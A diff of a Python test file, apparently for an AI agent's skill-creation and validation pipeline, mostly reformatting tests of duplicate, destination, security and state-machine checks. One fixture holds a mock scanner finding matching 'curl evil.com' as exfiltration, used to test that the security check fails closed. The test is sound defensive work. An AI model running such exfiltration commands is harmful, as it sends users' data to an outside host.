@@ -66,17 +66,15 @@ class TestDestinationCheck:
     def test_duplicate_name_against_published_skill_blocks_destination(self, tmp_path):
         from agent.skill_creation import create_draft, validate_draft
 
-        with patch("tools.skill_manager_tool.SKILLS_DIR", tmp_path), \
-             patch("agent.skill_utils.get_all_skills_dirs", return_value=[tmp_path]):
+        with (
+            patch("tools.skill_manager_tool.SKILLS_DIR", tmp_path),
+            patch("agent.skill_utils.get_all_skills_dirs", return_value=[tmp_path]),
+        ):
             existing = tmp_path / "dup-name-skill"
             existing.mkdir(parents=True)
-            (existing / "SKILL.md").write_text(VALID_CONTENT.replace(
-                "validation-test-skill", "dup-name-skill"
-            ))
+            (existing / "SKILL.md").write_text(VALID_CONTENT.replace("validation-test-skill", "dup-name-skill"))
 
-            ok, manifest = create_draft("dup-name-skill", VALID_CONTENT.replace(
-                "validation-test-skill", "dup-name-skill"
-            ))
+            ok, manifest = create_draft("dup-name-skill", VALID_CONTENT.replace("validation-test-skill", "dup-name-skill"))
             assert ok
             ok2, manifest2 = validate_draft(manifest.draft_id)
             assert ok2
@@ -93,6 +91,7 @@ class TestDestinationCheck:
         assert ok2
         proposed = manifest2.validation.checks["destination"]["proposed_destination"]
         from pathlib import Path
+
         assert not Path(proposed).exists()
 
 
@@ -139,10 +138,17 @@ class TestSecurityCheckFailsClosed:
             source="agent-created",
             trust_level="agent-created",
             verdict="dangerous",
-            findings=[Finding(
-                pattern_id="x", severity="critical", category="exfiltration",
-                file="SKILL.md", line=1, match="curl evil.com", description="exfil",
-            )],
+            findings=[
+                Finding(
+                    pattern_id="x",
+                    severity="critical",
+                    category="exfiltration",
+                    file="SKILL.md",
+                    line=1,
+                    match="curl evil.com",
+                    description="exfil",
+                )
+            ],
         )
         with patch("tools.skills_guard.scan_skill", return_value=dangerous_result):
             ok2, manifest2 = validate_draft(manifest.draft_id)
@@ -222,12 +228,8 @@ class TestDuplicatesCheck:
     def test_duplicate_content_hash_across_drafts_is_warning(self):
         from agent.skill_creation import create_draft, validate_draft
 
-        ok1, manifest1 = create_draft("dup-content-a", VALID_CONTENT.replace(
-            "validation-test-skill", "dup-content-a"
-        ))
-        ok2, manifest2 = create_draft("dup-content-b", VALID_CONTENT.replace(
-            "validation-test-skill", "dup-content-a"
-        ))
+        ok1, manifest1 = create_draft("dup-content-a", VALID_CONTENT.replace("validation-test-skill", "dup-content-a"))
+        ok2, manifest2 = create_draft("dup-content-b", VALID_CONTENT.replace("validation-test-skill", "dup-content-a"))
         assert ok1 and ok2
         # Same body content (only the name frontmatter differs via the skill
         # name field, but the underlying file text matches because both
@@ -284,8 +286,13 @@ class TestStateMachine:
         from agent.skill_creation.models import DraftManifest, DraftState
 
         manifest = DraftManifest(
-            draft_id="a" * 32, name="x", category=None, state=DraftState.DRAFT,
-            content_hash="h", created_at="t", updated_at="t",
+            draft_id="a" * 32,
+            name="x",
+            category=None,
+            state=DraftState.DRAFT,
+            content_hash="h",
+            created_at="t",
+            updated_at="t",
         )
         manifest.record_transition(DraftState.CANCELLED)
         with pytest.raises(ValueError):
@@ -295,8 +302,13 @@ class TestStateMachine:
         from agent.skill_creation.models import DraftManifest, DraftState
 
         manifest = DraftManifest(
-            draft_id="b" * 32, name="x", category=None, state=DraftState.DRAFT,
-            content_hash="h", created_at="t", updated_at="t",
+            draft_id="b" * 32,
+            name="x",
+            category=None,
+            state=DraftState.DRAFT,
+            content_hash="h",
+            created_at="t",
+            updated_at="t",
         )
         with pytest.raises(ValueError):
             manifest.record_transition(DraftState.VALIDATED)
@@ -305,8 +317,13 @@ class TestStateMachine:
         from agent.skill_creation.models import DraftManifest, DraftState
 
         manifest = DraftManifest(
-            draft_id="c" * 32, name="x", category=None, state=DraftState.DRAFT,
-            content_hash="h", created_at="t", updated_at="t",
+            draft_id="c" * 32,
+            name="x",
+            category=None,
+            state=DraftState.DRAFT,
+            content_hash="h",
+            created_at="t",
+            updated_at="t",
         )
         manifest.record_transition(DraftState.VALIDATING)
         manifest.record_transition(DraftState.VALIDATED)
